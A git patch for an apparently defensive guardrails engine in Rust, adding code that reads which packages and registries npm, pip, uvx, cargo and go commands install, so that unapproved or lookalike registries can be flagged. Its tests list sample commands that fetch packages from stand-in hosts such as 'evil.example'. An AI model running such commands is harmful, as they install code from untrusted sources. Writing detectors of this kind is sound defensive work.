@@ -1,0 +1,2360 @@
+# worktree: E:/guardrails-wt/issue-555
+# branch: feat/555-package-intel-argv
+# base: ba8fe8aec230c7ac4d1f7f38f072c7d532651b6b
+# apply: git checkout ba8fe8aec230c7ac4d1f7f38f072c7d532651b6b && git apply --index guardrails-wt-issue-555.patch
+diff --git a/crates/grdr-core/README.md b/crates/grdr-core/README.md
+index 406cc9af8eceee2d21d0bc0cec143f73ea5dcc3a..abf714336744e7bd5d7d3d18ae8f4a85828161ea 100644
+--- a/crates/grdr-core/README.md
++++ b/crates/grdr-core/README.md
+@@ -9,7 +9,7 @@ The evaluation engine program (`grdr-engine`), the `grdr` command line (offline
+ ## What it does
+ 
+ - **Policy** (`policy`): loads Cedar policy packs, applies Grants and the kill switch, and returns a Verdict and Receipt data. It ships the Essentials pack. `Engine` keeps per-session state between calls. A rule can test `context.schedule` (the active schedule window names, the UTC hour and weekday, and whether a maintenance window is active), which the engine derives from the decision timestamp and the window lists, never from a clock; a verdict cached for such a rule expires at the next window edge. Named IANA zones resolve with `jiff` platform defaults (bundled tzdb on Windows and `wasm32`, system `/usr/share/zoneinfo` on Linux and macOS), so hosts with different system tzdata versions may resolve the same IANA zone differently; `UTC` and fixed offsets are identical across hosts. It also writes an organisation's packs as a signed policy repository (`grdr.toml`, `layers/`, `packs/`, plus a manifest of file hashes and one signature) and verifies one against the organisation keys a caller pins, so a policy can move between servers as plain files. The `effective_policy_hash` of a set of packs ignores pack order, signatures and hit counters, so two servers holding the same policy report the same hash.
+-- **Analyse** (`analyze`): turns raw input into facts a rule can use. It parses POSIX shell, PowerShell and cmd command lines, classifies paths and network targets, scans content for secrets and decodes nested encodings within fixed budgets. It also reads what a command or tool-server call will write, send or delete from the argument roles in [`packs/lists/argument-roles.yaml`](../../packs/lists/), so the Essentials rules judge the effect rather than the spelling.
++- **Analyse** (`analyze`): turns raw input into facts a rule can use. It parses POSIX shell, PowerShell and cmd command lines, classifies paths and network targets, scans content for secrets and decodes nested encodings within fixed budgets. It also reads what a command or tool-server call will write, send or delete from the argument roles in [`packs/lists/argument-roles.yaml`](../../packs/lists/), so the Essentials rules judge the effect rather than the spelling. It reads the packages and registries a package-manager command installs or runs (`npm install <name>@<version>`, `npx -y <server>`, `uvx <server>`, `pip install --index-url <url> <name>`) from the table in [`packs/lists/package-managers.yaml`](../../packs/lists/), as package URLs and registry hosts, so threat intelligence can judge them; supporting another manager is one row in that table.
+ - **Detect** (`detect`): runs detection rules written in a Sigma-like YAML form, checks pack signatures and handles the kill switch. A Finding is checked against scoped, expiring suppressions before it is raised (`detect::suppression`): a suppressed match is counted and recorded but raises nothing. A rule declares typed tunables, such as a threshold or window, that organisation, group and device layers can change within bounds, and a locked value cannot be loosened further down (`detect::tunables`).
+ - **Session** (`session`): tracks what happened earlier in a session (for example a secret was read, then data left), applies session rules, and keeps the enforcement overlay (`overlay`) separate from [`grdr-session-join`](../grdr-session-join/). Session rule thresholds, including the mass-change breaker, come from the rules resolved for the session's organisation, groups and device (`session::tunables`). The policy `Engine` keeps a bounded number of sessions in memory (`endpoint.session` in `contracts/limits.toml`) and never evicts a session that carries a label or is frozen: clean sessions go first, least recently used first.
+ - **Audit** (`audit`): hash commitments and hash trees (Merkle trees, which let you prove one record belongs to a log without showing the rest) for the tamper-evident log.
+diff --git a/crates/grdr-core/src/analyze.rs b/crates/grdr-core/src/analyze.rs
+index 29149abe3ae39db92e979ce467402ac696e34c83..6dbb878d46fcd245163d8e226ba951b3ad80b89c 100644
+--- a/crates/grdr-core/src/analyze.rs
++++ b/crates/grdr-core/src/analyze.rs
+@@ -43,6 +43,9 @@ mod net_psl;
+ pub(crate) mod pack_io;
+ pub mod pack_lists;
+ mod pack_lists_data;
++pub mod package_argv;
++mod package_argv_catalog;
++mod package_argv_spec;
+ pub mod path;
+ mod path_rules;
+ mod risk;
+@@ -75,6 +78,9 @@ pub use crate::analyze::arg_roles::{ArgumentRoleCatalog, default_argument_role_c
+ pub use crate::analyze::cmd_wrappers_catalog::{
+     CommandWrapperCatalog, default_command_wrapper_catalog,
+ };
++pub use crate::analyze::package_argv_catalog::{
++    PackageManagerCatalog, default_package_manager_catalog,
++};
+ pub use crate::analyze::types::{Resolution, ShellLimits};
+ 
+ #[derive(Clone, PartialEq, Eq)]
+diff --git a/crates/grdr-core/src/analyze/effects.rs b/crates/grdr-core/src/analyze/effects.rs
+index 67752e2d7aa8c75f3a0f9dba39229622e63fad51..7207f7f63fa7274b40d7582f69891fdad2d31946 100644
+--- a/crates/grdr-core/src/analyze/effects.rs
++++ b/crates/grdr-core/src/analyze/effects.rs
+@@ -109,7 +109,7 @@ impl EffectSet {
+     }
+ }
+ 
+-fn effect_bound() -> usize {
++pub(crate) fn effect_bound() -> usize {
+     static BOUND: OnceLock<usize> = OnceLock::new();
+     *BOUND.get_or_init(|| {
+         load_embedded_limits()
+diff --git a/crates/grdr-core/src/analyze/package_argv.rs b/crates/grdr-core/src/analyze/package_argv.rs
+new file mode 100644
+index 0000000000000000000000000000000000000000..290c8351c67802afac53f12f563bf05035a404f9
+--- /dev/null
++++ b/crates/grdr-core/src/analyze/package_argv.rs
+@@ -0,0 +1,452 @@
++// SPDX-License-Identifier: Apache-2.0
++// SPDX-FileCopyrightText: The Guardrails ADR Authors
++
++//! Reads the packages and registries a package-manager command names from canonical argv (`P14`).
++//! It never names a tool: every tool is a row of the package-manager table.
++
++use std::collections::BTreeSet;
++
++use grdr_model::CommandParseStatus;
++
++use crate::analyze::arg_roles::ArgumentRoleCatalog;
++use crate::analyze::cmd::CanonicalClause;
++use crate::analyze::cmd_wrappers::unwrap_prefix_command;
++use crate::analyze::effects::effect_bound;
++use crate::analyze::package_argv_catalog::{
++    ManagerCommand, ManagerTool, PackageManagerCatalog, PackageScope,
++};
++use crate::analyze::package_argv_spec::{Candidate, parse_candidate, registry_host};
++use crate::analyze::risk::evaluate_exec_target;
++
++/// A registry or direct-source host a command reaches, and whether the table approves it.
++#[derive(Debug, Clone, PartialEq, Eq, PartialOrd, Ord)]
++pub struct RegistryUse {
++    pub host: String,
++    pub approved: bool,
++}
++
++/// What a command installs or runs: package URLs (purls) and the registry hosts it names.
++#[derive(Debug, Clone, PartialEq, Eq, Default)]
++pub struct PackageUse {
++    pub purls: Vec<String>,
++    pub registries: Vec<RegistryUse>,
++}
++
++struct ScannedArgs<'a> {
++    operands: Vec<&'a str>,
++    flag_values: Vec<(&'a str, &'a str)>,
++}
++
++struct Collector<'a> {
++    catalog: &'a PackageManagerCatalog,
++    bound: usize,
++    purls: BTreeSet<String>,
++    registries: BTreeSet<RegistryUse>,
++}
++
++impl PackageUse {
++    #[must_use]
++    pub fn is_empty(&self) -> bool {
++        self.purls.is_empty() && self.registries.is_empty()
++    }
++}
++
++impl PackageManagerCatalog {
++    /// Packages and registries named by the command `target`, over every clause it runs.
++    #[must_use]
++    pub fn package_use(&self, roles: &ArgumentRoleCatalog, target: &str) -> PackageUse {
++        let (_, _, tree) =
++            evaluate_exec_target(target, CommandParseStatus::Resolved, String::new());
++        let Some(tree) = tree else {
++            return PackageUse::default();
++        };
++        let mut collector = Collector {
++            catalog: self,
++            bound: effect_bound(),
++            purls: BTreeSet::new(),
++            registries: BTreeSet::new(),
++        };
++        for clause in &tree.clauses {
++            collector.read_clause(roles, clause);
++        }
++        PackageUse {
++            purls: collector.purls.into_iter().collect(),
++            registries: collector.registries.into_iter().collect(),
++        }
++    }
++}
++
++impl Collector<'_> {
++    fn read_clause(&mut self, roles: &ArgumentRoleCatalog, clause: &CanonicalClause) {
++        let argv = unwrap_prefix_command(&clause.argv);
++        let Some((first, rest)) = argv.split_first() else {
++            return;
++        };
++        let name = roles.canonical_program_name(first);
++        let Some((tool_name, args)) = self.launched_tool(roles, name, rest) else {
++            return;
++        };
++        let catalog = self.catalog;
++        let Some(tool) = catalog.tool_named(&tool_name) else {
++            return;
++        };
++        let scanned = scan_args(tool, args);
++        let Some(command) = tool
++            .commands
++            .iter()
++            .find(|command| command.matches_words(&scanned.operands))
++        else {
++            return;
++        };
++        self.read_command(tool, command, &scanned);
++    }
++
++    fn launched_tool<'a>(
++        &self,
++        roles: &ArgumentRoleCatalog,
++        name: String,
++        args: &'a [String],
++    ) -> Option<(String, &'a [String])> {
++        let launchers = &self.catalog.launchers;
++        if !launchers.names.contains(&name) {
++            return Some((name, args));
++        }
++        let at = args
++            .iter()
++            .position(|arg| launchers.flags.iter().any(|flag| flag == arg))?;
++        let module = args.get(at.checked_add(1)?)?;
++        let tail = args.get(at.checked_add(2)?..)?;
++        Some((roles.canonical_program_name(module), tail))
++    }
++
++    fn read_command(
++        &mut self,
++        tool: &ManagerTool,
++        command: &ManagerCommand,
++        scanned: &ScannedArgs<'_>,
++    ) {
++        for (flag, value) in &scanned.flag_values {
++            if has_flag(&tool.registry_flags, flag) {
++                self.add_registry(tool, value);
++            }
++        }
++        let spec_values: Vec<&str> = scanned
++            .flag_values
++            .iter()
++            .filter(|(flag, _)| has_flag(&command.spec_flags, flag))
++            .map(|(_, value)| *value)
++            .collect();
++        let after_words = scanned.operands.get(command.words.len()..).unwrap_or(&[]);
++        let named: Vec<&str> = if spec_values.is_empty() {
++            match command.scope {
++                PackageScope::All => after_words.to_vec(),
++                PackageScope::First => after_words.iter().take(1).copied().collect(),
++                PackageScope::None => Vec::new(),
++            }
++        } else {
++            spec_values
++        };
++        let version_flag = scanned
++            .flag_values
++            .iter()
++            .find(|(flag, _)| has_flag(&tool.version_flags, flag))
++            .map(|(_, value)| *value);
++        for raw in named {
++            match parse_candidate(raw, version_flag) {
++                Candidate::Package(coordinate) => {
++                    self.add_purl(coordinate.purl(&tool.purl_type));
++                }
++                Candidate::Purl(purl) => self.add_purl(purl),
++                Candidate::Source(url) => self.add_registry(tool, url),
++                Candidate::Skip => {}
++            }
++        }
++    }
++
++    fn add_purl(&mut self, purl: String) {
++        if self.purls.len() < self.bound {
++            self.purls.insert(purl);
++        }
++    }
++
++    fn add_registry(&mut self, tool: &ManagerTool, raw: &str) {
++        let Some(host) = registry_host(raw) else {
++            return;
++        };
++        if self.registries.len() < self.bound {
++            let approved = self.catalog.is_approved_registry(&tool.purl_type, &host);
++            self.registries.insert(RegistryUse { host, approved });
++        }
++    }
++}
++
++fn has_flag(flags: &[String], flag: &str) -> bool {
++    flags.iter().any(|f| f == flag)
++}
++
++fn scan_args<'a>(tool: &ManagerTool, args: &'a [String]) -> ScannedArgs<'a> {
++    let mut operands = Vec::new();
++    let mut flag_values = Vec::new();
++    let mut flags_ended = false;
++    let mut iter = args.iter().map(String::as_str);
++    while let Some(arg) = iter.next() {
++        if flags_ended || !arg.starts_with('-') || arg == "-" {
++            operands.push(arg);
++        } else if arg == "--" {
++            flags_ended = true;
++        } else {
++            let (flag, inline) = match arg.split_once('=') {
++                Some((flag, value)) if arg.starts_with("--") => (flag, Some(value)),
++                _ => (arg, None),
++            };
++            if has_flag(&tool.value_flags, flag)
++                && let Some(value) = inline.or_else(|| iter.next())
++            {
++                flag_values.push((flag, value));
++            }
++        }
++    }
++    ScannedArgs {
++        operands,
++        flag_values,
++    }
++}
++
++#[cfg(test)]
++mod tests {
++    use super::*;
++    use crate::analyze::arg_roles::default_argument_role_catalog;
++    use crate::analyze::package_argv_catalog::default_package_manager_catalog;
++
++    fn read(command: &str) -> PackageUse {
++        let catalog = default_package_manager_catalog().expect("embedded table loads");
++        let roles = default_argument_role_catalog().expect("roles load");
++        catalog.package_use(roles, command)
++    }
++
++    fn purls(command: &str) -> Vec<String> {
++        read(command).purls
++    }
++
++    fn registries(command: &str) -> Vec<(String, bool)> {
++        read(command)
++            .registries
++            .into_iter()
++            .map(|r| (r.host, r.approved))
++            .collect()
++    }
++
++    #[test]
++    fn install_and_run_forms_name_their_package() {
++        let cases: &[(&str, &[&str])] = &[
++            (
++                "npm install guardrails-fake-helper@1.0.5",
++                &["pkg:npm/guardrails-fake-helper@1.0.5"],
++            ),
++            ("npm i evil-pkg", &["pkg:npm/evil-pkg"]),
++            (
++                "npm install -g @scope/name@2.0.0 --save-dev left-pad",
++                &["pkg:npm/@scope/name@2.0.0", "pkg:npm/left-pad"],
++            ),
++            ("pnpm add evil@1.2.3", &["pkg:npm/evil@1.2.3"]),
++            ("pnpm --dir app add evil@1.2.3", &["pkg:npm/evil@1.2.3"]),
++            ("pnpm dlx evil-mcp", &["pkg:npm/evil-mcp"]),
++            ("yarn add evil@1.2.3", &["pkg:npm/evil@1.2.3"]),
++            ("yarn global add evil", &["pkg:npm/evil"]),
++            ("bun add evil@3.0.0", &["pkg:npm/evil@3.0.0"]),
++            ("bunx evil-mcp", &["pkg:npm/evil-mcp"]),
++            ("npx -y evil-mcp", &["pkg:npm/evil-mcp"]),
++            ("npx -y @scope/mcp@latest --stdio", &["pkg:npm/@scope/mcp"]),
++            ("npx --package foo bar --flag", &["pkg:npm/foo"]),
++            ("npm exec evil-mcp", &["pkg:npm/evil-mcp"]),
++            ("uvx evil-mcp", &["pkg:pypi/evil-mcp"]),
++            ("uvx ruff@0.5.0 check", &["pkg:pypi/ruff@0.5.0"]),
++            ("uvx --from evil-pkg tool", &["pkg:pypi/evil-pkg"]),
++            ("uv tool run evil-mcp", &["pkg:pypi/evil-mcp"]),
++            (
++                "uv pip install requests==2.31.0",
++                &["pkg:pypi/requests@2.31.0"],
++            ),
++            ("uv add evil-lib", &["pkg:pypi/evil-lib"]),
++            ("uv run --with evil-lib script.py", &["pkg:pypi/evil-lib"]),
++            ("pip install requests", &["pkg:pypi/requests"]),
++            (
++                "pip3 install 'flask>=2' \"Django[argon2]==4.2\"",
++                &["pkg:pypi/Django@4.2", "pkg:pypi/flask"],
++            ),
++            ("python -m pip install evil", &["pkg:pypi/evil"]),
++            ("python3 -m uv pip install evil", &["pkg:pypi/evil"]),
++            ("pipx run --spec evil-cli cli", &["pkg:pypi/evil-cli"]),
++            (
++                "cargo install ripgrep --version 14.0.0",
++                &["pkg:cargo/ripgrep@14.0.0"],
++            ),
++            (
++                "cargo add serde@1.0.200 tokio",
++                &["pkg:cargo/serde@1.0.200", "pkg:cargo/tokio"],
++            ),
++            (
++                "go install example.com/tool@v1.2.3",
++                &["pkg:golang/example.com/tool@v1.2.3"],
++            ),
++            (
++                "go run example.com/tool@latest",
++                &["pkg:golang/example.com/tool"],
++            ),
++            (
++                "npm install pkg:npm/guardrails-fake-helper@1.0.5",
++                &["pkg:npm/guardrails-fake-helper@1.0.5"],
++            ),
++        ];
++        for (command, expected) in cases {
++            let mut got = purls(command);
++            got.sort();
++            let mut want: Vec<String> = expected.iter().map(|s| (*s).to_owned()).collect();
++            want.sort();
++            assert_eq!(got, want, "command `{command}`");
++        }
++    }
++
++    #[test]
++    fn wrappers_and_chains_are_read_through() {
++        for command in [
++            "sudo npm install evil",
++            "env CI=1 npm install evil",
++            "bash -c 'npm install evil'",
++            "cd app && npm install evil",
++            "/usr/local/bin/npm install evil",
++            "npm.cmd install evil",
++        ] {
++            assert_eq!(purls(command), ["pkg:npm/evil"], "command `{command}`");
++        }
++    }
++
++    #[test]
++    fn commands_without_coordinates_read_as_empty() {
++        for command in [
++            "ls -la",
++            "git status",
++            "npm install",
++            "npm run build",
++            "npm test",
++            "cargo build --locked",
++            "pip install -r requirements.txt",
++            "pip install .",
++            "pip install ./vendor/pkg",
++            "pip install -e ../lib",
++            "npm install $PKG",
++            "go build ./...",
++            "python script.py",
++            "uv run script.py",
++            "",
++        ] {
++            assert!(
++                read(command).is_empty(),
++                "command `{command}`: {:?}",
++                read(command)
++            );
++        }
++    }
++
++    #[test]
++    fn registry_flags_and_direct_sources_name_a_registry() {
++        assert_eq!(
++            registries("pip install --index-url https://evil.example/simple requests"),
++            [("evil.example".to_owned(), false)]
++        );
++        assert_eq!(
++            registries(
++                "pip install --extra-index-url=https://user:pw@mirror.example:8443/s requests"
++            ),
++            [("mirror.example".to_owned(), false)]
++        );
++        assert_eq!(
++            registries("npm install --registry https://registry.npmjs.org/ left-pad"),
++            [("registry.npmjs.org".to_owned(), true)]
++        );
++        assert_eq!(
++            registries("pip install https://evil.example/pkg.whl"),
++            [("evil.example".to_owned(), false)]
++        );
++        assert_eq!(
++            registries("npm install https://evil.example/pkg.tgz"),
++            [("evil.example".to_owned(), false)]
++        );
++        assert_eq!(
++            registries("uvx --index-url https://files.pythonhosted.org/simple evil"),
++            [("files.pythonhosted.org".to_owned(), true)]
++        );
++        assert!(registries("pip install requests").is_empty());
++    }
++
++    #[test]
++    fn lookalike_hosts_are_not_approved() {
++        assert_eq!(
++            registries("npm install --registry https://evilregistry.npmjs.org.evil.example/ x"),
++            [("evilregistry.npmjs.org.evil.example".to_owned(), false)]
++        );
++        assert_eq!(
++            registries("npm install --registry https://notregistry.npmjs.org/ x"),
++            [("notregistry.npmjs.org".to_owned(), false)]
++        );
++        assert_eq!(
++            registries("npm install --registry https://eu.registry.npmjs.org/ x"),
++            [("eu.registry.npmjs.org".to_owned(), true)]
++        );
++    }
++
++    #[test]
++    fn a_new_package_manager_is_a_data_change() {
++        let table = r#"
++format: grdr.package-managers.v1
++pack_id: test
++approved_registries:
++  brew: ["formulae.example"]
++tools:
++  - names: ["brewx"]
++    purl_type: brew
++    registry_flags: ["--tap-url"]
++    commands:
++      - words: ["install|reinstall"]
++        packages: all
++"#;
++        let catalog = PackageManagerCatalog::from_yaml(table).expect("table parses");
++        let roles = default_argument_role_catalog().expect("roles load");
++        let got = catalog.package_use(
++            roles,
++            "brewx install evilbrew@1.0.0 --tap-url https://tap.example/x",
++        );
++        assert_eq!(got.purls, ["pkg:brew/evilbrew@1.0.0"]);
++        assert_eq!(
++            got.registries,
++            [RegistryUse {
++                host: "tap.example".into(),
++                approved: false
++            }]
++        );
++        assert!(read("brewx install evilbrew@1.0.0").is_empty());
++    }
++
++    #[test]
++    fn a_malformed_table_is_refused() {
++        let cases = [
++            ("a wrong header", "format: other\ntools: []\n"),
++            ("no tools", "format: grdr.package-managers.v1\n"),
++            (
++                "an unknown package scope",
++                "format: grdr.package-managers.v1\ntools:\n  - names: [\"x\"]\n    purl_type: npm\n    commands:\n      - words: [\"add\"]\n        packages: some\n",
++            ),
++            (
++                "no purl type",
++                "format: grdr.package-managers.v1\ntools:\n  - names: [\"x\"]\n    commands:\n      - words: [\"add\"]\n        packages: all\n",
++            ),
++            (
++                "registry flags without an approved row",
++                "format: grdr.package-managers.v1\ntools:\n  - names: [\"x\"]\n    purl_type: npm\n    registry_flags: [\"--registry\"]\n    commands:\n      - words: [\"add\"]\n        packages: all\n",
++            ),
++        ];
++        for (name, table) in cases {
++            assert!(PackageManagerCatalog::from_yaml(table).is_err(), "{name}");
++        }
++    }
++}
+diff --git a/crates/grdr-core/src/analyze/package_argv_catalog.rs b/crates/grdr-core/src/analyze/package_argv_catalog.rs
+new file mode 100644
+index 0000000000000000000000000000000000000000..52ed1514ab594ed7dcd87dafbf04ff36ebe08291
+--- /dev/null
++++ b/crates/grdr-core/src/analyze/package_argv_catalog.rs
+@@ -0,0 +1,256 @@
++// SPDX-License-Identifier: Apache-2.0
++// SPDX-FileCopyrightText: The Guardrails ADR Authors
++
++//! Package-manager table: how each tool's argv names a package and a registry (`P14`).
++
++use std::collections::BTreeMap;
++use std::sync::OnceLock;
++
++use grdr_model::yaml::{YamlValue, parse_yaml};
++
++use crate::analyze::pack_io::pack_list_max_bytes;
++
++pub(crate) const EMBEDDED_PACKAGE_MANAGERS_YAML: &str =
++    include_str!("../../../../packs/lists/package-managers.yaml");
++
++const PACKAGE_MANAGERS_FORMAT: &str = "grdr.package-managers.v1";
++const MAX_TOOLS: usize = 256;
++const MAX_COMMANDS_PER_TOOL: usize = 64;
++
++#[derive(Debug, Clone, Copy, PartialEq, Eq)]
++pub(crate) enum PackageScope {
++    All,
++    First,
++    None,
++}
++
++#[derive(Debug, Clone)]
++pub(crate) struct ManagerCommand {
++    pub(crate) words: Vec<Vec<String>>,
++    pub(crate) scope: PackageScope,
++    pub(crate) spec_flags: Vec<String>,
++}
++
++#[derive(Debug, Clone)]
++pub(crate) struct ManagerTool {
++    names: Vec<String>,
++    pub(crate) purl_type: String,
++    pub(crate) value_flags: Vec<String>,
++    pub(crate) registry_flags: Vec<String>,
++    pub(crate) version_flags: Vec<String>,
++    pub(crate) commands: Vec<ManagerCommand>,
++}
++
++#[derive(Debug, Clone)]
++pub(crate) struct ModuleLaunchers {
++    pub(crate) names: Vec<String>,
++    pub(crate) flags: Vec<String>,
++}
++
++#[derive(Debug, Clone)]
++pub struct PackageManagerCatalog {
++    pub(crate) launchers: ModuleLaunchers,
++    approved_registries: BTreeMap<String, Vec<String>>,
++    tools: Vec<ManagerTool>,
++}
++
++impl ManagerCommand {
++    pub(crate) fn matches_words(&self, operands: &[&str]) -> bool {
++        self.words.len() <= operands.len()
++            && self
++                .words
++                .iter()
++                .zip(operands)
++                .all(|(alternatives, operand)| {
++                    alternatives
++                        .iter()
++                        .any(|word| word.eq_ignore_ascii_case(operand))
++                })
++    }
++}
++
++impl ManagerTool {
++    fn is_named(&self, name: &str) -> bool {
++        self.names.iter().any(|n| n == name)
++    }
++}
++
++impl PackageManagerCatalog {
++    pub fn from_yaml(yaml_src: &str) -> Result<Self, String> {
++        let max_bytes = usize::try_from(pack_list_max_bytes()?).unwrap_or(usize::MAX);
++        if yaml_src.len() > max_bytes {
++            return Err("package managers YAML exceeds byte limit".into());
++        }
++        let doc =
++            parse_yaml(yaml_src).map_err(|e| format!("invalid package managers YAML: {e}"))?;
++        if doc.get("format").and_then(YamlValue::as_str) != Some(PACKAGE_MANAGERS_FORMAT) {
++            return Err("package managers YAML has an unexpected `format` header".into());
++        }
++        let tool_items = doc
++            .get("tools")
++            .and_then(YamlValue::as_seq)
++            .ok_or("package managers YAML needs a `tools` sequence")?;
++        if tool_items.len() > MAX_TOOLS {
++            return Err("package managers `tools` exceeds bound".into());
++        }
++        let approved_registries = parse_approved_registries(&doc)?;
++        let tools: Vec<ManagerTool> = tool_items
++            .iter()
++            .map(parse_tool)
++            .collect::<Result<_, _>>()?;
++        for tool in &tools {
++            if !approved_registries.contains_key(&tool.purl_type) && !tool.registry_flags.is_empty()
++            {
++                return Err(format!(
++                    "package manager `{}` names registry flags but `approved_registries` has no `{}` row",
++                    tool.names.join("|"),
++                    tool.purl_type
++                ));
++            }
++        }
++        let launchers = doc.get("module_launchers").map_or_else(
++            || {
++                Ok(ModuleLaunchers {
++                    names: Vec::new(),
++                    flags: Vec::new(),
++                })
++            },
++            |node| {
++                Ok::<_, String>(ModuleLaunchers {
++                    names: lower_strings(node, "names")?,
++                    flags: strings(node, "flags")?,
++                })
++            },
++        )?;
++        Ok(Self {
++            launchers,
++            approved_registries,
++            tools,
++        })
++    }
++
++    pub(crate) fn tool_named(&self, name: &str) -> Option<&ManagerTool> {
++        self.tools.iter().find(|tool| tool.is_named(name))
++    }
++
++    pub(crate) fn is_approved_registry(&self, purl_type: &str, host: &str) -> bool {
++        self.approved_registries
++            .get(purl_type)
++            .is_some_and(|hosts| {
++                hosts.iter().any(|approved| {
++                    host == approved
++                        || host
++                            .strip_suffix(approved.as_str())
++                            .is_some_and(|head| head.ends_with('.'))
++                })
++            })
++    }
++}
++
++/// The embedded table, built once.
++pub fn default_package_manager_catalog() -> Result<&'static PackageManagerCatalog, &'static str> {
++    static CACHE: OnceLock<Result<PackageManagerCatalog, String>> = OnceLock::new();
++    CACHE
++        .get_or_init(|| PackageManagerCatalog::from_yaml(EMBEDDED_PACKAGE_MANAGERS_YAML))
++        .as_ref()
++        .map_err(|_| "embedded package managers YAML catalog failed to load")
++}
++
++fn strings(node: &YamlValue, key: &str) -> Result<Vec<String>, String> {
++    node.get(key).map_or_else(
++        || Ok(Vec::new()),
++        |value| {
++            value
++                .try_to_string_list()
++                .map_err(|e| format!("`{key}`: {e}"))
++        },
++    )
++}
++
++fn lower_strings(node: &YamlValue, key: &str) -> Result<Vec<String>, String> {
++    Ok(strings(node, key)?
++        .into_iter()
++        .map(|s| s.to_ascii_lowercase())
++        .collect())
++}
++
++fn parse_approved_registries(doc: &YamlValue) -> Result<BTreeMap<String, Vec<String>>, String> {
++    let Some(rows) = doc.get("approved_registries") else {
++        return Ok(BTreeMap::new());
++    };
++    let map = rows
++        .as_map()
++        .ok_or("`approved_registries` must be a mapping")?;
++    map.iter()
++        .map(|(purl_type, hosts)| {
++            hosts
++                .try_to_string_list()
++                .map(|list| {
++                    let lower = list.into_iter().map(|h| h.to_ascii_lowercase()).collect();
++                    (purl_type.clone(), lower)
++                })
++                .map_err(|e| format!("`approved_registries.{purl_type}`: {e}"))
++        })
++        .collect()
++}
++
++fn parse_tool(node: &YamlValue) -> Result<ManagerTool, String> {
++    let names = lower_strings(node, "names")?;
++    if names.is_empty() {
++        return Err("package manager needs `names`".into());
++    }
++    let purl_type = node
++        .get("purl_type")
++        .and_then(YamlValue::as_str)
++        .filter(|t| !t.is_empty())
++        .ok_or_else(|| format!("package manager `{}` needs a `purl_type`", names.join("|")))?
++        .to_owned();
++    let command_items = node
++        .get("commands")
++        .and_then(YamlValue::as_seq)
++        .ok_or_else(|| format!("package manager `{}` needs `commands`", names.join("|")))?;
++    if command_items.len() > MAX_COMMANDS_PER_TOOL {
++        return Err("package manager exceeds command bound".into());
++    }
++    let commands: Vec<ManagerCommand> = command_items
++        .iter()
++        .map(parse_command)
++        .collect::<Result<_, _>>()?;
++    let registry_flags = strings(node, "registry_flags")?;
++    let version_flags = strings(node, "version_flags")?;
++    let mut value_flags = strings(node, "takes_value")?;
++    value_flags.extend(registry_flags.iter().cloned());
++    value_flags.extend(version_flags.iter().cloned());
++    value_flags.extend(commands.iter().flat_map(|c| c.spec_flags.iter().cloned()));
++    Ok(ManagerTool {
++        names,
++        purl_type,
++        value_flags,
++        registry_flags,
++        version_flags,
++        commands,
++    })
++}
++
++fn parse_command(node: &YamlValue) -> Result<ManagerCommand, String> {
++    let words = strings(node, "words")?
++        .iter()
++        .map(|alternatives| {
++            alternatives
++                .split('|')
++                .map(|word| word.trim().to_ascii_lowercase())
++                .collect()
++        })
++        .collect();
++    let scope = match node.get("packages").and_then(YamlValue::as_str) {
++        Some("all") => PackageScope::All,
++        Some("first") => PackageScope::First,
++        Some("none") => PackageScope::None,
++        _ => return Err("package manager command needs `packages`: all, first or none".into()),
++    };
++    Ok(ManagerCommand {
++        words,
++        scope,
++        spec_flags: strings(node, "spec_flags")?,
++    })
++}
+diff --git a/crates/grdr-core/src/analyze/package_argv_spec.rs b/crates/grdr-core/src/analyze/package_argv_spec.rs
+new file mode 100644
+index 0000000000000000000000000000000000000000..e7e0de4390d51f61871e16e76644b43d50250835
+--- /dev/null
++++ b/crates/grdr-core/src/analyze/package_argv_spec.rs
+@@ -0,0 +1,156 @@
++// SPDX-License-Identifier: Apache-2.0
++// SPDX-FileCopyrightText: The Guardrails ADR Authors
++
++//! Reads one package operand or registry value of a package-manager command (`P14`).
++
++const PURL_PREFIX: &str = "pkg:";
++const SCHEME_SEPARATOR: &str = "://";
++const NAME_EXTRAS_OPEN: char = '[';
++const NAME_EXTRAS_CLOSE: char = ']';
++const VERSION_MARKERS: [&str; 2] = ["===", "=="];
++const RANGE_MARKERS: [char; 8] = ['>', '<', '!', '~', ',', ';', ' ', '\t'];
++
++#[derive(Debug, Clone, PartialEq, Eq)]
++pub(crate) struct Coordinate {
++    name: String,
++    version: Option<String>,
++}
++
++#[derive(Debug, Clone, PartialEq, Eq)]
++pub(crate) enum Candidate<'a> {
++    Package(Coordinate),
++    Purl(String),
++    Source(&'a str),
++    Skip,
++}
++
++impl Coordinate {
++    pub(crate) fn purl(&self, purl_type: &str) -> String {
++        match &self.version {
++            Some(version) => format!("{PURL_PREFIX}{purl_type}/{}@{version}", self.name),
++            None => format!("{PURL_PREFIX}{purl_type}/{}", self.name),
++        }
++    }
++}
++
++/// Classifies one operand. `version_flag` is the value of the tool's version flag, used when the
++/// operand carries no version of its own.
++pub(crate) fn parse_candidate<'a>(raw: &'a str, version_flag: Option<&str>) -> Candidate<'a> {
++    if raw.contains(SCHEME_SEPARATOR) {
++        return Candidate::Source(raw);
++    }
++    if let Some(purl) = raw.strip_prefix(PURL_PREFIX) {
++        return if is_plain_token(purl) {
++            Candidate::Purl(raw.to_owned())
++        } else {
++            Candidate::Skip
++        };
++    }
++    if is_local_or_dynamic(raw) {
++        return Candidate::Skip;
++    }
++    let Some((name, rest)) = split_name(raw) else {
++        return Candidate::Skip;
++    };
++    let Some(version) = read_version(rest) else {
++        return Candidate::Skip;
++    };
++    let version = version
++        .or_else(|| version_flag.filter(|v| is_concrete_version(v)))
++        .map(str::to_owned);
++    Candidate::Package(Coordinate {
++        name: name.to_owned(),
++        version,
++    })
++}
++
++/// The lower-case host of a registry value: a URL, or a bare host name that holds a dot.
++pub(crate) fn registry_host(raw: &str) -> Option<String> {
++    let after_scheme = match raw.split_once(SCHEME_SEPARATOR) {
++        Some((_, rest)) => rest,
++        None if is_bare_host(raw) => raw,
++        None => return None,
++    };
++    let authority = after_scheme.split(['/', '?', '#']).next()?;
++    let host_port = authority.rsplit('@').next()?;
++    let host = match host_port.strip_prefix('[') {
++        Some(bracketed) => bracketed.split(']').next()?,
++        None => host_port.split(':').next()?,
++    };
++    let lower = host.trim().to_ascii_lowercase();
++    (!lower.is_empty() && lower.bytes().all(is_host_byte)).then_some(lower)
++}
++
++fn is_bare_host(raw: &str) -> bool {
++    raw.contains('.') && !raw.contains(['/', '\\']) && raw.bytes().all(is_host_byte)
++}
++
++fn is_host_byte(byte: u8) -> bool {
++    byte.is_ascii_alphanumeric() || matches!(byte, b'.' | b'-' | b'_' | b':')
++}
++
